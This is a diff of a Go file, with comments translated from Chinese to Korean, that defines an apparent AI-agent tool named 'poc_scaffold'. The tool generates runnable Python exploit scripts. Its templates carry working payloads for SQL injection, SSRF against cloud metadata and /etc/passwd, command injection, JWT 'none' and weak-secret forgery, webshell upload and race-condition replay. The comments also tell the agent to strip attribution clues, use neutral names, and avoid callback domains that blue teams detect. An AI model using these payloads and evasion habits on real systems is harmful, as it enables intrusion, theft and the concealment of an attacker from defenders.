@@ -30,16 +30,16 @@ import (
 
 const pocCommon = `#!/usr/bin/env python3
 # -*- coding: utf-8 -*-
-"""PoC scaffold (__CLASS__) — 改这三处即可用：
-   BASE  = 目标地址（可命令行覆盖 argv[1]）
-   PARAM = 参数名（argv[2]）
-   PAYLOADS = 载荷列表
-判据：输出以 MATCH 开头的行 = 命中；最后打印 SUMMARY。
+"""PoC scaffold (__CLASS__) — 이 세 곳만 바꾸면 사용 가능:
+   BASE  = 대상 주소(명령줄에서 argv[1]로 덮어쓸 수 있음)
+   PARAM = 매개변수 이름(argv[2])
+   PAYLOADS = 페이로드 목록
+판정: 출력이 MATCH로 시작하는 줄 = 적중; 마지막에 SUMMARY를 출력한다.
 
-输出卫生（写 fact/finding/report 前必做）：
-- 报错里的本地路径（/home/<user>/...、C:\\Users\\<user>\\...、/opt/<datadir>/...）一律替换成 <sandbox>，
-  目标侧响应/日志里出现操作者环境路径 = 归因线索。
-- 上报到目标的脚本用中性命名：函数/变量用 fetch/verify/persist 等通用词，不写含部署环境或个人标识的注释。
+출력 위생(fact/finding/report를 쓰기 전 필수):
+- 오류 안의 로컬 경로(/home/<user>/...、C:\\Users\\<user>\\...、/opt/<datadir>/...)는 모두 <sandbox>로 바꾼다,
+  대상 측 응답/로그에 운영자 환경 경로가 나타남 = 귀인 단서.
+- 대상에 보고하는 스크립트는 중립적 이름을 사용한다: 함수/변수는 fetch/verify/persist 등 일반적인 단어를 쓰고, 배포 환경이나 개인 식별 정보가 포함된 주석을 쓰지 않는다.
 """
 import sys, ssl, json, re, time, threading, urllib.request, urllib.parse, urllib.error
 
@@ -76,13 +76,13 @@ def show(label, status, body, ms):
 def finish(hits, total):
     print("SUMMARY hits=%d total=%d" % (len(hits), total))
     if not hits:
-        print("[!] 无命中：先确认基准请求可达（status>0），再换编码/换参数位置/换载荷来源；不要据此判死。")
+        print("[!] 적중 없음: 먼저 기준 요청이 도달 가능한지(status>0) 확인하고, 그다음 인코딩/매개변수 위치/페이로드 출처를 바꿔라; 이것만으로 실패로 단정하지 마라.")
 `
 
 var pocTemplates = map[string]string{
 	"sqli": `BASE_T = BASE
 PAYLOADS = ["'", "\"", "')", "') OR '1'='1", "' OR '1'='1' -- -", "\" OR \"1\"=\"1", "1' AND SLEEP(3)-- -", "1) AND SLEEP(3)-- -"]
-# 预期运行：python3 本文件 <url> <param> [--post]
+# 예상 실행: python3 이 파일 <url> <param> [--post]
 POST = "--post" in sys.argv
 hits = []
 base_s, _, base_b, _ = (fetch(BASE, "POST", "x=1") if POST else fetch(BASE))
@@ -122,9 +122,9 @@ for p in PATHS:
         hits.append(p); print("MATCH lfi payload=%r status=%s" % (p, st))
 finish(hits, len(PATHS))
 `,
-	"ssrf": `# 把 CANARY 换成平台回连监听器地址（先 listener_start 开一个 HTTP 监听器，或用任务已配的回连通道）。
-# 禁止用 webhook.site / interact.sh / oast.* 等公共回连域名——公共回连域是公开指纹
-# （蓝队/DNS 层直接规则化），且证据不可控。元数据地址只做只读 GET。
+	"ssrf": `# CANARY를 플랫폼 콜백 리스너 주소로 바꾸세요(먼저 listener_start로 HTTP 리스너를 열거나, 작업에 이미 구성된 콜백 채널을 사용).
+# webhook.site / interact.sh / oast.* 등 공용 콜백 도메인을 사용하지 마세요——공용 콜백 도메인은 공개 지문이며
+# (블루팀/DNS 계층에서 바로 규칙화됨), 증거도 통제할 수 없습니다. 메타데이터 주소는 읽기 전용 GET만 수행합니다.
 CANARY = "http://127.0.0.1:9/canary"
 TARGETS = [CANARY, "http://169.254.169.254/latest/meta-data/", "http://metadata.google.internal/computeMetadata/v1/", "http://100.100.100.200/latest/meta-data/", "file:///etc/passwd", "gopher://127.0.0.1:6379/_PING"]
 hits = []
@@ -136,8 +136,8 @@ for p in TARGETS:
         hits.append(p); print("MATCH ssrf payload=%r status=%s" % (p, st))
 finish(hits, len(TARGETS))
 `,
-	"idor": `# 用法：python3 本文件 <url含FUZZ或带param> <param> <id1> <id2>
-# 两个 id 用同一身份访问，比较状态码/长度/关键字段；差异=可枚举越权线索（还需换成他人对象复核）。
+	"idor": `# 사용법: python3 이 파일 <url에 FUZZ 포함 또는 param 포함> <param> <id1> <id2>
+# 두 id를 같은 신원으로 접근하여 상태 코드/길이/핵심 필드를 비교; 차이=열거 가능한 권한 우회 단서(다른 사람 객체로 바꿔 재검증 필요).
 ID1 = sys.argv[3] if len(sys.argv) > 3 else "1"
 ID2 = sys.argv[4] if len(sys.argv) > 4 else "2"
 hits = []
@@ -151,7 +151,7 @@ s1, t1 = outs[ID1]; s2, t2 = outs[ID2]
 if s1 == 200 and s2 == 200 and t1 != t2:
     hits.append("both-200-diff"); print("MATCH idor ids=%s,%s len=%d/%d" % (ID1, ID2, len(t1), len(t2)))
 elif s1 in (401,403) and s2 == 200:
-    hits.append("auth-diff"); print("MATCH idor 一个被拒一个成功 ids=%s,%s" % (ID1, ID2))
+    hits.append("auth-diff"); print("MATCH idor 하나는 거부됨 하나는 성공 ids=%s,%s" % (ID1, ID2))
 finish(hits, 2)
 `,
 	"jwt": `import base64, hmac, hashlib
@@ -160,22 +160,22 @@ def b64d(s):
     s += "=" * (-len(s) % 4); return base64.urlsafe_b64decode(s)
 def b64e(b):
     return base64.urlsafe_b64encode(b).rstrip(b"=").decode()
-print("[*] token 长度=%d" % len(TOKEN))
+print("[*] token 길이=%d" % len(TOKEN))
 try:
     h, p, sig = TOKEN.split(".")
     print("[*] header=", b64d(h).decode("utf-8","replace"))
     print("[*] payload=", b64d(p).decode("utf-8","replace"))
 except Exception as e:
-    print("[!] token 不像 JWT：", e)
+    print("[!] token이 JWT가 아닌 것 같습니다:", e)
     sys.exit(0)
-# none 算法
+# none 알고리즘
 for alg in ("none", "None", "NONE"):
     forged = b64e(json.dumps({"alg": alg, "typ": "JWT"}).encode()) + "." + p + "."
     st, _, bd, ms = fetch(BASE, headers={"Authorization": "Bearer " + forged})
     show("alg=" + alg, st, bd, ms)
     if st == 200:
         print("MATCH jwt-none alg=%s" % alg)
-# 弱密钥
+# 약한 키
 SECRETS = ["secret", "password", "123456", "jwt", "changeme", "key", "test", "admin"]
 hits = []
 for sec in SECRETS:
@@ -185,7 +185,7 @@ for sec in SECRETS:
         hits.append(sec); print("MATCH jwt-weak-secret secret=%r" % sec)
 finish(hits, len(SECRETS))
 `,
-	"upload": `# 用法：python3 本文件 <upload_url> <param> [shell_content]
+	"upload": `# 사용법: python3 이 파일 <upload_url> <param> [shell_content]
 UPLOAD = BASE
 FIELD = PARAM
 SHELL = sys.argv[3] if len(sys.argv) > 3 else "<?php echo 'ok'; ?>"
@@ -202,10 +202,10 @@ for name in NAMES:
     st, hd, bd, ms = fetch(UPLOAD, "POST", body, {"Content-Type": "multipart/form-data; boundary=" + BOUND})
     show(name, st, bd, ms)
     txt = bd.decode("utf-8", "replace") if isinstance(bd, bytes) else str(bd)
-    if st in (200, 201, 302) and re.search(r'(?i)(success|uploaded|上传成功|/upload|\.php)', txt):
+    if st in (200, 201, 302) and re.search(r'(?i)(success|uploaded|업로드 성공|/upload|\.php)', txt):
         hits.append(name); print("MATCH upload name=%r status=%s" % (name, st))
 finish(hits, len(NAMES))
-print("[*] 下一步：从响应/路径规律找落地地址，http_request 访问并确认回显；不是回显型就试解析执行。")
+print("[*] 다음 단계: 응답/경로 규칙에서 업로드된 파일의 실제 경로를 찾고, http_request로 접근해 응답 출력을 확인하세요. 응답 출력형이 아니면 파싱/실행을 시도하세요.")
 `,
 	"cmdi": `PAYLOADS = [";id", "|id", "||id", "&id", "&&id", "$(id)", "%0aid", ";whoami", "|ping -c 1 127.0.0.1"]
 hits = []
@@ -217,7 +217,7 @@ for p in PAYLOADS:
         hits.append(p); print("MATCH cmdi payload=%r status=%s" % (p, st))
 finish(hits, len(PAYLOADS))
 `,
-	"race": `# 并发重放同一状态变更请求（改价/领券/提现），检查是否有 >1 次成功。
+	"race": `# 동일한 상태 변경 요청(가격 변경/쿠폰 수령/출금)을 동시 재생하여 >1회 성공 여부를 확인합니다.
 THREADS = int(sys.argv[3]) if len(sys.argv) > 3 else 20
 PATH_KEY = sys.argv[4] if len(sys.argv) > 4 else PARAM
 results = []
@@ -233,9 +233,9 @@ for t in ths: t.join()
 ok = [r for r in results if r[1] in (200, 201, 302)]
 print(json.dumps({"total": len(results), "ok": len(ok), "sample": ok[:5]}, ensure_ascii=False))
 if len(ok) > 1:
-    print("MATCH race 并发成功 %d/%d —— 需再核对业务状态（订单/余额）确认重复生效" % (len(ok), THREADS))
+    print("MATCH race 동시 성공 %d/%d —— 주문/잔액 등 비즈니스 상태를 다시 확인하여 중복 적용 여부를 확인해야 합니다" % (len(ok), THREADS))
 else:
-    print("[!] 未见并发成功；换更精确的变更接口/带正确 token/减小间隔再试。")
+    print("[!] 동시 성공이 보이지 않습니다. 더 정확한 변경 인터페이스/올바른 token 포함/간격을 줄여 다시 시도하세요.")
 `,
 }
 
@@ -253,16 +253,16 @@ func (t *ToolSet) pocScaffold() actool.CoreTool {
 	sort.Strings(classes) // 错误提示里顺序稳定，便于模型/人对照
 	return readTool(
 		"poc_scaffold",
-		"按漏洞类别生成一个【可运行的 Python 利用/验证骨架】并落进任务共享目录（shared/scripts），"+
-			"返回脚本路径与运行命令。骨架已含基线对照、载荷列表、命中判据；你只需改 URL/参数/载荷。"+
-			"类别：sqli/ssti/lfi/ssrf/idor/jwt/upload/cmdi/race。\n"+
-			"这是「把验证沉淀成可重复 PoC」的入口：一次生成 → run_script 执行 → 按输出改载荷 → 再跑，"+
-			"而不是每次从零手写 curl。没有命中时脚本会打印排查提示，不等于漏洞不存在。",
+		"취약점 유형별로 【실행 가능한 Python 익스플로잇/검증 스켈레톤】을 생성해 작업 공유 디렉터리(shared/scripts)에 배치합니다,"+
+			"스크립트 경로와 실행 명령을 반환합니다. 골격에는 이미 기준 비교, 페이로드 목록, 적중 판정 기준이 포함되어 있으므로 URL/매개변수/페이로드만 수정하면 됩니다."+
+			"카테고리: sqli/ssti/lfi/ssrf/idor/jwt/upload/cmdi/race.\n"+
+			"검증을 반복 가능한 PoC로 만드는 진입점입니다: 한 번 생성 → run_script 실행 → 출력에 맞춰 페이로드 수정 → 다시 실행,"+
+			"매번 처음부터 curl을 직접 작성하는 대신입니다. 매칭되지 않으면 스크립트가 문제 해결 힌트를 출력하며, 취약점이 없다는 뜻은 아닙니다.",
 		obj(map[string]any{
-			"vulnclass": str("漏洞类别：" + strings.Join(classes, "/")),
-			"target":    str("目标地址；含 FUZZ 时替换为载荷，否则按 param 注入查询参数"),
-			"param":     str("参数名（如 id / url / file / q）"),
-			"name":      str("脚本文件名（可选，默认 <class>-<随机段>.py）"),
+			"vulnclass": str("취약점 카테고리:" + strings.Join(classes, "/")),
+			"target":    str("대상 주소; FUZZ가 포함되면 페이로드로 치환하고, 아니면 param에 따라 쿼리 매개변수로 주입"),
+			"param":     str("매개변수 이름(예: id / url / file / q)"),
+			"name":      str("스크립트 파일명(선택 사항, 기본 <class>-<무작위 세그먼트>.py)"),
 		}, "vulnclass", "target"),
 		func(_ context.Context, in json.RawMessage) (actool.Result, error) {
 			var a struct {
@@ -275,14 +275,14 @@ func (t *ToolSet) pocScaffold() actool.CoreTool {
 			class := strings.ToLower(strings.TrimSpace(a.VulnClass))
 			tpl, ok := pocTemplates[class]
 			if !ok {
-				return actool.Errorf("不支持的类别: " + class + "（可用：" + strings.Join(classes, "/") + "）"), nil
+				return actool.Errorf("지원되지 않는 카테고리: " + class + "(사용 가능: " + strings.Join(classes, "/") + "）"), nil
 			}
 			if strings.TrimSpace(a.Target) == "" {
-				return actool.Errorf("target 不能为空"), nil
+				return actool.Errorf("target은 비어 있을 수 없습니다"), nil
 			}
 			dir := t.sharedDir()
 			if dir == "" {
-				return actool.Errorf("任务共享目录不可用（runDir 未注入）"), nil
+				return actool.Errorf("태스크 공유 디렉터리 사용 불가(runDir 미주입)"), nil
 			}
 			param := strings.TrimSpace(a.Param)
 			if param == "" {
@@ -304,16 +304,16 @@ func (t *ToolSet) pocScaffold() actool.CoreTool {
 			content := header + "\n" + tpl
 			path := filepath.Join(dir, "scripts", name)
 			if err := os.WriteFile(path, []byte(content), 0o755); err != nil {
-				return actool.Errorf("写入脚本失败: " + err.Error()), nil
+				return actool.Errorf("스크립트 작성 실패: " + err.Error()), nil
 			}
 			return jsonResult(map[string]any{
 				"path":      path,
 				"vulnclass": class,
 				"run_with_bash": fmt.Sprintf("timeout 300 python3 %s %s %s",
 					shellQuote(path), shellQuote(a.Target), shellQuote(param)),
-				"note": "先跑一遍看基线与命中；按输出修改 PAYLOADS/参数位置后再次 run_script。" +
-					"生成的是骨架不是成品——把它当起点，命中的判据要能写进 report_finding 的 evidence。" +
-					"写 fact/finding 前按脚本头部「输出卫生」抹掉本地路径；脚本本身用中性命名，不改成含标识的文件名。",
+				"note": "먼저 한 번 실행해 기준선과 히트를 확인하고, 출력에 맞춰 PAYLOADS/파라미터 위치를 수정한 뒤 run_script를 다시 실행하세요." +
+					"생성 결과는 완성품이 아닌 골격입니다——시작점으로 삼고, 적중 판단 기준은 report_finding의 evidence에 기록할 수 있어야 합니다." +
+					"fact/finding을 쓰기 전 스크립트 머리말의 '출력 위생'에 따라 로컬 경로를 제거한다; 스크립트 자체는 중립적인 이름을 사용하고 식별자를 포함한 파일명으로 바꾸지 않는다.",
 			})
 		},
 	)
